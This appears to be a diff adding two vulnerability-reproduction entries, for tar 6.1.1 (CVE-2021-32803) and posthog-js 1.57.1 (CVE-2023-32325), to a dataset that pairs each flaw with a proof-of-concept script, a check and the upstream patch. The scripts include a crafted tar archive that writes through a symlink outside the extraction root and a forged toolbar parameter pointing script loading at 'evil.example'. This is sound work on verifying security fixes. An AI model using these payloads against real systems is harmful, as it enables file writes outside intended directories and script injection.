@@ -260726,4 +260726,291 @@ index e485afe..73cd8b5 100644
  /**
 `,
   },
+  {
+    name: "tar-old",
+    version: "6.1.1",
+    file: "lib/unpack.js",
+    line: 467,
+    project: "tar",
+    slug: "tar-symlink-dircache-write",
+    title: "a file entry was written through a symlink that had replaced its directory",
+    summary:
+      "the extraction cache still recorded `x` as a directory after an archive made `x` a symlink, so the following `x/ginkoid` entry was written through the link to `outside/ginkoid`, outside the extraction root (CVE-2021-32803).",
+    example:
+      "an archive with three entries, Directory `x`, SymbolicLink `x` to `../outside`, then File `x/ginkoid`, extracts in 6.1.1 with no warning and creates `outside/ginkoid`. In 6.1.2 the entry is skipped with `TAR_ENTRY_ERROR` and the message `Cannot extract through symbolic link`, so `outside/ginkoid` never appears. The symlink itself is still created.",
+    cause:
+      "the unpacker remembers directories it created so it does not `lstat` them again. When a later entry replaced the directory with a symlink, the cache kept the path and the following write never checked that its parent was still a real directory. The fix removes a non-directory entry and its children from the cache, as upstream 6.1.2 does.",
+    action: "unpackArchive()",
+    observation: "leaked",
+    actual: true,
+    expected: false,
+    invariant: "keepsWritesInside",
+    property:
+      "the record unpacks the three-entry archive into a fresh directory and `keepsWritesInside` requires nothing to appear in the sibling `outside` directory, the symlink to exist, and the unpacker to report a `TAR_ENTRY_ERROR` warning.",
+    trace: String.raw`State 1: <Initial predicate>
+/\ tested = FALSE
+/\ leaked = TRUE
+/\ symlink = TRUE
+/\ warned = FALSE
+
+State 2: <unpackArchive>
+/\ tested = TRUE
+/\ leaked = TRUE
+/\ symlink = TRUE
+/\ warned = FALSE`,
+    states: 2,
+    dependencies: [
+      "chownr@2.0.0",
+      "fs-minipass@2.1.0",
+      "minipass@3.3.6",
+      "minizlib@2.1.2",
+      "mkdirp@1.0.4",
+      "yallist@4.0.0",
+    ],
+    model: `import { outputs } from "./outputs.ts";
+
+let tested = false;
+let leaked = true;
+let symlink = true;
+let warned = false;
+
+export const unpackArchive = () => {
+  tested = true;
+  leaked = outputs.leaked === true;
+  symlink = outputs.symlink === true;
+  warned = outputs.warned === true;
+};
+
+export const keepsWritesInside = () => !tested || (!leaked && symlink && warned);`,
+    record: `import { mkdirSync, mkdtempSync, existsSync, lstatSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { createRequire } from "node:module";
+
+const require = createRequire(import.meta.url);
+const tar = require("./package/index.js");
+
+const buildTar = (entries) => {
+  const blocks = [];
+  for (const entry of entries) {
+    const header = Buffer.alloc(512);
+    header.write(entry.path, 0, 100, "utf8");
+    header.write("644", 100, 8, "utf8");
+    header.write("0", 108, 8, "utf8");
+    header.write("0", 116, 8, "utf8");
+    header.write((entry.data ? Buffer.byteLength(entry.data) : 0).toString(8), 124, 12, "utf8");
+    header.write("00000000000", 136, 12, "utf8");
+    header.write("        ", 148, 8, "utf8");
+    header.write(entry.type || "0", 156, 1, "utf8");
+    if (entry.link) header.write(entry.link, 157, 100, "utf8");
+    header.write("ustar\\u000000", 257, 8, "utf8");
+    let sum = 0;
+    for (const byte of header) sum += byte;
+    header.write(\`\${sum.toString(8).padStart(6, "0")}\\u0000 \`, 148, 8, "utf8");
+    blocks.push(header);
+    if (entry.data) {
+      const body = Buffer.from(entry.data);
+      blocks.push(body, Buffer.alloc((512 - (body.length % 512)) % 512));
+    }
+  }
+  blocks.push(Buffer.alloc(1024));
+  return Buffer.concat(blocks);
+};
+
+const root = mkdtempSync(join(tmpdir(), "tar-study-"));
+const outside = join(root, "outside");
+const cwd = join(root, "root");
+mkdirSync(outside);
+mkdirSync(cwd);
+
+const archive = buildTar([
+  { path: "x", type: "5" },
+  { path: "x", type: "2", link: "../outside" },
+  { path: "x/ginkoid", data: "ginkoid" },
+]);
+
+const warnings = [];
+await new Promise((resolve, reject) => {
+  new tar.Unpack({ cwd })
+    .on("warn", (code, message) => warnings.push([code, message]))
+    .on("error", reject)
+    .on("close", resolve)
+    .end(archive);
+});
+
+console.log(
+  JSON.stringify({
+    leaked: existsSync(join(outside, "ginkoid")),
+    symlink: lstatSync(join(cwd, "x")).isSymbolicLink(),
+    warned: warnings.some(([code]) => code === "TAR_ENTRY_ERROR"),
+  }),
+);
+`,
+    patch: `diff --git a/lib/unpack.js b/lib/unpack.js
+index 216fa71..edaf783 100644
+--- a/lib/unpack.js
++++ b/lib/unpack.js
+@@ -467,2 +467,15 @@ class Unpack extends Parser {
+   [CHECKFS2] (entry, done) {
++    // if we are not creating a directory, and the path is in the dirCache,
++    // then that means we are about to delete the directory we created
++    // previously, and it is no longer going to be a directory, and neither
++    // is any of its children.
++    if (entry.type !== 'Directory') {
++      for (const path of this.dirCache.keys()) {
++        if (path === entry.absolute ||
++            path.indexOf(entry.absolute + '/') === 0 ||
++            path.indexOf(entry.absolute + '\\\\') === 0)
++          this.dirCache.delete(path)
++      }
++    }
++
+     this[MKDIR](path.dirname(entry.absolute), this.dmode, er => {
+@@ -531,2 +544,11 @@ class UnpackSync extends Unpack {
+   [CHECKFS] (entry) {
++    if (entry.type !== 'Directory') {
++      for (const path of this.dirCache.keys()) {
++        if (path === entry.absolute ||
++            path.indexOf(entry.absolute + '/') === 0 ||
++            path.indexOf(entry.absolute + '\\\\') === 0)
++          this.dirCache.delete(path)
++      }
++    }
++
+     const er = this[MKDIR](path.dirname(entry.absolute), this.dmode, neverCalled)
+`,
+  },
+  {
+    name: "posthog-js-old",
+    version: "1.57.1",
+    file: "src/extensions/toolbar.ts",
+    line: 102,
+    project: "posthog-js",
+    slug: "posthog-toolbar-api-url",
+    title: "the toolbar loaded its script from an apiURL kept in the URL hash",
+    summary:
+      "`loadToolbar` took the toolbar script host from the parameters it was handed, and those come from the URL hash or localStorage, so a crafted link could point `static/toolbar.js` at any origin and run its code on the page (CVE-2023-32325).",
+    example:
+      "the record loads the toolbar with the parameters a stored session would hold, `{ token: 'phc_test', apiURL: 'https://evil.example' }`. In 1.57.1 the script element is created with `src` on `https://evil.example/static/toolbar.js`, so the attacker's file executes with the page's privileges; in 1.57.2 the same call uses `https://app.posthog.com`, the configured `api_host`, and the params' `apiURL` is overwritten before it is passed on.",
+    cause:
+      "the script host was `params?.['apiURL'] || get_config('api_host')`, and the parameters are deserialized from `#__posthog=`/`#state=` or the `_postHogToolbarParams` storage entry. The fix always uses the configured host and merges it after the spread of the untrusted parameters, as release 1.57.2 does.",
+    action: "loadToolbar()",
+    observation: "evil",
+    actual: true,
+    expected: false,
+    invariant: "usesConfiguredHost",
+    property:
+      "the record loads the toolbar with a forged `apiURL` and `usesConfiguredHost` requires the created script to come from the configured `https://app.posthog.com` and not from `https://evil.example`.",
+    trace: String.raw`State 1: <Initial predicate>
+/\ tested = FALSE
+/\ evil = TRUE
+/\ configured = FALSE
+
+State 2: <loadToolbar>
+/\ tested = TRUE
+/\ evil = TRUE
+/\ configured = FALSE`,
+    states: 2,
+    bundle: "node",
+    entry: "src/loader-module.ts",
+    dependencies: ["fflate@0.4.8", "jsdom@31.3.0"],
+    model: `import { outputs } from "./outputs.ts";
+
+let tested = false;
+let evil = true;
+let configured = false;
+
+export const loadToolbar = () => {
+  tested = true;
+  evil = outputs.evil === true;
+  configured = outputs.configured === true;
+};
+
+export const usesConfiguredHost = () => !tested || (!evil && configured);`,
+    record: `import { JSDOM } from "jsdom";
+
+const dom = new JSDOM("<!doctype html><html><body></body></html>", { url: "https://example.com/page" });
+const window = dom.window;
+globalThis.window = window;
+globalThis.document = window.document;
+globalThis.localStorage = window.localStorage;
+globalThis.location = window.location;
+globalThis.history = window.history;
+globalThis.XMLHttpRequest = window.XMLHttpRequest;
+
+const { default: posthog } = await import("./module.js");
+posthog.toolbar.loadToolbar({ token: "phc_test", apiURL: "https://evil.example" });
+
+const script = window.document.querySelector("script[src]");
+const source = script ? script.src : "";
+
+console.log(
+  JSON.stringify({
+    evil: source.startsWith("https://evil.example/"),
+    configured: source.startsWith("https://app.posthog.com/"),
+  }),
+);
+`,
+    patch: `diff --git a/src/extensions/toolbar.ts b/src/extensions/toolbar.ts
+index 17351c7c4..5cc071b6e 100644
+--- a/src/extensions/toolbar.ts
++++ b/src/extensions/toolbar.ts
+@@ -21,7 +21,6 @@ export class Toolbar {
+         ) {
+             this.loadToolbar({
+                 ...toolbarParams,
+-                apiURL: this.instance.get_config('api_host'),
+             })
+         }
+     }
+@@ -80,10 +79,6 @@ export class Toolbar {
+                 delete toolbarParams.userIntent
+             }
+ 
+-            if (!toolbarParams.apiURL) {
+-                toolbarParams.apiURL = this.instance.get_config('api_host')
+-            }
+-
+             if (toolbarParams['token'] && this.instance.get_config('token') === toolbarParams['token']) {
+                 this.loadToolbar(toolbarParams)
+                 return true
+@@ -102,10 +97,9 @@ export class Toolbar {
+         // only load the toolbar once, even if there are multiple instances of PostHogLib
+         ;(window as any)['_postHogToolbarLoaded'] = true
+ 
+-        // the toolbar does not use the \`jsURL\` as that route is cached for 24 hours.
+         // By design array.js, recorder.js, and toolbar.js are served from Django with no or limited caching, not from our CDN
+         // Django respects the query params for caching, returning a 304 if appropriate
+-        const host = params?.['apiURL'] || this.instance.get_config('api_host')
++        const host = this.instance.get_config('api_host')
+         const timestampToNearestThirtySeconds = Math.floor(Date.now() / 30000) * 30000
+         const toolbarUrl = \`\${host}\${
+             host.endsWith('/') ? '' : '/'
+@@ -115,10 +109,9 @@ export class Toolbar {
+             this.instance.get_config('advanced_disable_toolbar_metrics')
+ 
+         const toolbarParams = {
+-            apiURL: host, // defaults to api_host from the instance config if nothing else set
+-            jsURL: host, // defaults to api_host from the instance config if nothing else set
+             token: this.instance.get_config('token'),
+             ...params,
++            apiURL: host, // defaults to api_host from the instance config if nothing else set
+             ...(disableToolbarMetrics ? { instrument: false } : {}),
+         }
+ 
+diff --git a/src/types.ts b/src/types.ts
+index a010c7180..526b525fb 100644
+--- a/src/types.ts
++++ b/src/types.ts
+@@ -269,8 +269,6 @@ export type ToolbarVersion = 'toolbar'
+ 
+ /* sync with posthog */
+ export interface ToolbarParams {
+-    apiURL?: string
+-    jsURL?: string
+     token?: string /** public posthog-js token */
+     temporaryToken?: string /** private temporary user token */
+     actionId?: number
+`,
+  },
 ];
